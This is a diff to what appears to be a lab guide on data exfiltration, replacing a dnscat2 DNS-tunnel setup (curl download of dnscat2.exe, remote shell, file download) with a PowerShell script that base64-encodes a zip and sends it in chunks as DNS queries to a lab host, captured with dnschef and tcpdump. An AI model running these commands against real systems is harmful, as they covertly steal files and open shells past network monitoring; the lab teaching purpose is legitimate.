@@ -256,35 +256,37 @@ tar -xzvf enum_out.tar.gz -C /home/champuser/Desktop/tar_output/
 
 ## DNS
 ### DNS exfiltration works by encoding file data into DNS query subdomains. The data rides inside legitimate-looking DNS traffic.
-**Install and start a dnscat server:**
+**To make this easier, we are going to compress the zip archive:**
 ```
-git clone https://github.com/iagox86/dnscat2.git
-cd dnscat2/server
-gem install bundler
-bundle install
-ruby dnscat2.rb
+Compress-Archive -Path "C:\temp\archives\*" -DestinationPath "C:\temp\all_files.zip"
 ```
-* Note the secret key you receive, you will need it for the Windows VM
 
-**Open up the port 8000 channel again:**
+**Start dnschef:**
 ```
-python3 -m http.server 8000
+sudo dnschef --fakeip=10.0.17.39 --interface=0.0.0.0 -q
+
+# in a second terminal, capture DNS traffic with tcpdump
+sudo tcpdump -i any udp port 53 -w ~/Desktop/dns_exfil.pcap -v
 ```
-**On Windows:**
+On Windows, encode and send as DNS chunks
 ```
-curl.exe http://10.0.17.39:8000/dnscat2.exe -o dnscat2.exe
-.\dnscat2.exe --secret=<SECRETKEY> 10.0.17.39
+$file = "C:\temp\all_files.zip"
+$bytes = [IO.File]::ReadAllBytes($file)
+$b64 = [Convert]::ToBase64String($bytes)
+$chunks = $b64 -split '(.{40})' | Where-Object { $_ }
+$i = 0
+foreach ($chunk in $chunks) {
+    Resolve-DnsName "$i.$chunk.exfil.10.0.17.39" -ErrorAction SilentlyContinue
+    $i++
+    Start-Sleep -Milliseconds 100
+}
+Write-Host "Done. Sent $i chunks."
 ```
-**Once the connection is established:**
+On Kali, capture everything:
 ```
-dnscat2> sessions
-dnscat2> session -i 1
-command (SESSION) 1> shell
+sudo tcpdump -i any udp port 53 -w ~/Desktop/dns_exfil_all.pcap -v
 ```
-**Use the shell to upload the files over the DNS tunnel:**
-```
-command (SESSION) 1> download C:\\temp\\archives\\enum_out.tar.gz /home/kali/Desktop/
-```
+
 ### Demo Video
 
 ## HTTP
